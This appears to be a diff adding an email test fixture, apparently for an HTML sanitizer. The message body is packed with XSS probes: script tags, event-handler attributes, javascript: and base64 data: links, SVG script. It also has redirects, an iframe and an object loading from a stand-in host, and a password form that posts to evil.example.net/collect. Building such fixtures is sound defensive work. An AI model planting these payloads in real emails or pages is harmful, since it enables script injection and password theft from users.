@@ -1,0 +1,13 @@
+From: sender@example.com
+To: rcpt@example.com
+Subject: Hostile HTML
+Message-ID: <hostile-html@example.com>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head><base href="https://evil.example.net/"><meta http-equiv="refresh" content="0;url=https://evil.example.net/"><style>body{background:url(https://evil.example.net/bg.png)} .x{color:red}</style><script>alert(1)</script></head>
+<body onload="alert(2)"><p class="x" onclick="alert(3)" style="color:blue;behavior:url(x.htc)">Click <a href="javascript:alert(4)">here</a> or <a href="https://example.com/ok" target="_self">there</a>.</p>
+<iframe src="https://evil.example.net/frame"></iframe><form action="https://evil.example.net/collect"><input name="password" type="password"><button>Send</button></form>
+<object data="https://evil.example.net/x.swf"></object><svg><script>alert(5)</script><a xlink:href="javascript:alert(6)">svg</a></svg>
+<img src="x" onerror="alert(7)"><a href="data:text/html;base64,PHNjcmlwdD5hbGVydCg4KTwvc2NyaXB0Pg==">data link</a>
+</body></html>
